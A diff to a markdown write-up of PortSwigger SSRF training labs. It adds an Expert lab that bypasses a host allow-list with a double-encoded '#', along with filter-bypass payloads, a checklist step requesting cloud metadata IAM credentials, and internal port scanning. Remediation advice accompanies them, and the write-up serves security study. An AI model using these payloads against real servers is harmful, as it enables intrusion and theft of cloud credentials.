@@ -1,8 +1,8 @@
-# SSRF — Three Labs, Three Layers of Trust
+# SSRF — Four Labs, Four Layers of Trust
 
 Server-Side Request Forgery is one sentence long: **the application takes a URL from the user and fetches it from the server.** Everything else — the filters, the encodings, the redirects — is the story of how developers try to make that sentence safe and fail.
 
-All three labs below were solved on PortSwigger Web Security Academy in a single session: one Apprentice, two Practitioner.
+All four labs below were solved on PortSwigger Web Security Academy in a single session: one Apprentice, two Practitioner, and one Expert.
 
 ---
 
@@ -240,31 +240,106 @@ Break either link and the chain fails:
 
 ---
 
-## 5. The pattern
+## 5. Lab — SSRF with whitelist-based input filter (Expert)
+
+**Goal:** same objective, against an allow-list. Only one host is permitted.
+
+### Observation
+
+The baseline is an absolute URL again:
+
+```
+stockApi = http://stock.weliketoshop.net:8080/product/stock/check?productId=1&storeId=1
+```
+
+Three probes, one variable each, mapped the control:
+
+| Payload | Response | Conclusion |
+|---|---|---|
+| `http://127.0.0.1/…` | `400 "External stock check host must be stock.weliketoshop.net"` | the check is on the **host** |
+| `http://stock.weliketoshop.net:8080/admin` | `400 "Missing parameter"` | the host **passed** — the path is unconstrained |
+| `http://stock.weliketoshop.net:8080@127.0.0.1/` | `400 "External stock check host must be …"` | the parser is **correct** — userinfo `@` does not fool it |
+
+The third result is the important one. A naive *"does the string contain the allowed host"* check would have fallen to `@`, which is the first trick everyone tries. It did not. This validator genuinely parses the URL and extracts the hostname.
+
+### The idea: three parsers, three opinions
+
+```
+http://localhost:80%2523@stock.weliketoshop.net/admin/delete?username=carlos
+     └─ host I want ──┘  └?┘ └─────── host the filter sees ──────┘
+```
+
+| Component | What it sees |
+|---|---|
+| The whitelist validator | `stock.weliketoshop.net` → allowed |
+| The decoder | `%2523` → `%23` → `#` → the authority **ends here** |
+| The HTTP client | connects to `localhost:80` |
+
+`#` marks a fragment: everything after it is not part of the address. The validator decoded once and saw a harmless string; the client decoded twice and saw a delimiter.
+
+### Exploit — the stepping stones
+
+Each step is evidence, not a guess:
+
+| # | Payload | Response | What it proves |
+|---|---|---|---|
+| 3 | `http://username@stock.weliketoshop.net/` | `500` | the parser accepts userinfo |
+| 4 | `http://username#@stock.weliketoshop.net/` | **`400`** | a **raw** `#` is decoded by the filter → rejected |
+| 5 | `http://username%2523@stock.weliketoshop.net/` | **`500`** | the filter passed it! the crash is the seam |
+| 6 | `http://localhost:80%2523@stock.weliketoshop.net/admin/delete?username=carlos` | **`302 Location: /admin`** | 🎯 executed |
+
+Step 5 is the turning point. A `500` is not a failure — it is the server *attempting the connection the filter was supposed to prevent*. The validator approved a URL that the HTTP client could not resolve, because the two disagreed about where the host ended.
+
+### Proof
+
+The admin interface was reached and `carlos` deleted; `302 → /admin` is the confirmation redirect.
+
+### Root cause
+
+The URL is parsed **twice, by two different components, with different decoding rules**:
+
+1. The validator decodes the value once (form decoding), then parses it and reads the hostname.
+2. The HTTP client receives the once-decoded value and interprets `%23` as a fragment delimiter, which terminates the authority.
+
+Validation happens at **parse time** on one representation; use happens at **request time** on another. Nothing guarantees the two are the same.
+
+### Fix
+
+- Validate on the **URL object the client will actually use** — build it once, validate it, then pass *that object* to the fetch call.
+- Reject URLs containing `@`, `#`, `%23`, or percent-encoded delimiters in the authority.
+- Resolve the hostname and check the resolved IP against private ranges.
+- Disable redirect following and re-validate on every hop.
+- Never return the raw upstream body.
+
+---
+
+## 6. The pattern
 
 | Lab | What the server trusted | Where the bypass lived |
 |---|---|---|
 | Basic SSRF | the client's URL, completely | no filter at all |
 | Blacklist | a substring check on the URL | the gap between one decode and two |
 | Open redirect | a relative path, then followed a redirect | a second endpoint the filter cannot see |
+| Whitelist (Expert) | a URL parsed by the validator | the gap between *parse time* and *request time* |
 
 Every step up adds a control, and every control adds a seam. **The seam is the vulnerability.**
 
 ---
 
-## 6. Findings table
+## 7. Findings table
 
 | # | Lab | Class | Impact | Severity |
 |---|---|---|---|---|
 | 1 | Basic SSRF | SSRF — no validation | internal admin access, user deletion | Critical |
 | 2 | Blacklist filter | SSRF — filter bypass by double encoding | same, against a "protected" endpoint | Critical |
 | 3 | Open redirection | SSRF + open redirect (chained) | same, defeating a path-only control | Critical |
+| 4 | Whitelist filter (Expert) | SSRF — authority termination via double-encoded `#` | internal admin access against a host allow-list | Critical |
 
 In production, the impact of the same primitive grows: `169.254.169.254` yields cloud credentials, and internal-only APIs accept unauthenticated calls from `localhost`.
 
 ---
 
-## 7. Remediation
+## 8. Remediation
 
 1. **Do not let the client choose the destination.** Accept an identifier, map it server-side to a URL.
 2. **Allow-list, do not blocklist.** Scheme + host + port, exact match.
@@ -277,7 +352,7 @@ In production, the impact of the same primitive grows: `169.254.169.254` yields 
 
 ---
 
-## 8. Testing checklist
+## 9. Testing checklist
 
 - [ ] Does any parameter contain a full URL, hostname or path? Send it to `http://127.0.0.1/` and read the body.
 - [ ] Does the app take a **relative path**? Try an absolute URL, then try the path form again — note which the server expects.
@@ -285,12 +360,13 @@ In production, the impact of the same primitive grows: `169.254.169.254` yields 
 - [ ] Blocked on a word? Try `127.1`, `2130706433`, `0x7f000001`, `%2561dmin`, `%2e%2e`, case variants.
 - [ ] Filter passed? Look for a **second endpoint** on the app that redirects (`path=`, `url=`, `redirect=`, `next=`, `return=`).
 - [ ] Chain them: put the open redirect **inside** the SSRF parameter.
+- [ ] Allow-list? Probe it: change the host, then the path, then add `@user` before the allowed host, then `#`, then `%2523`.
 - [ ] On cloud targets, request `http://169.254.169.254/latest/meta-data/iam/security-credentials/`.
 - [ ] Port scanning through the SSRF: `:22`, `:3306`, `:6379`, `:9200` — response timing and error text reveal what is listening.
 
 ---
 
-## 9. Lessons
+## 10. Lessons
 
 1. **Read the baseline request of *this* application before writing a payload.** A URL copied from a previous lab cost three rounds of debugging: the target took a relative path, not an absolute URL.
 2. **`Content-Length` is an instruction, not metadata.** A hand-edited body with a stale length makes the server read a truncated request. The symptom is not a length error — it is a misleading `Invalid URL`. Check it first, always.
@@ -299,5 +375,7 @@ In production, the impact of the same primitive grows: `169.254.169.254` yields 
 5. **Filter behaviour tells you its design.** `%61` blocked means it decodes before comparing; therefore `%2561` works. The failure was information, not a setback.
 6. **A silent `302` can be success.** `Location: /admin` after a DELETE means the action ran and the app redirected. Read the `Location`, not the status alone.
 7. **The best bypass does not touch the filter.** In lab 3 the filter was never wrong — it was simply guarding the wrong request. Chaining an open redirect made it irrelevant.
-8. **Read the response body, not the title.** The proof of SSRF is never `200 OK`; it is internal data you should not have — an admin panel, a user list, a metadata document.
-9. **Impact grows with the network.** The same primitive is low severity against a public host and critical when the internal network holds admin panels or cloud credentials.
+8. **A `500` can be the breakthrough.** In the Expert lab, the error appeared at exactly the step where the filter approved a URL the HTTP client could not resolve. The crash marked the seam between the two parsers. Do not dismiss server errors as "not working yet" — read which component produced them.
+9. **Validation at parse time is not validation at request time.** The strongest filter in these four labs parsed correctly, and still lost, because the client parsed again with different rules.
+10. **Read the response body, not the title.** The proof of SSRF is never `200 OK`; it is internal data you should not have — an admin panel, a user list, a metadata document.
+11. **Impact grows with the network.** The same primitive is low severity against a public host and critical when the internal network holds admin panels or cloud credentials.
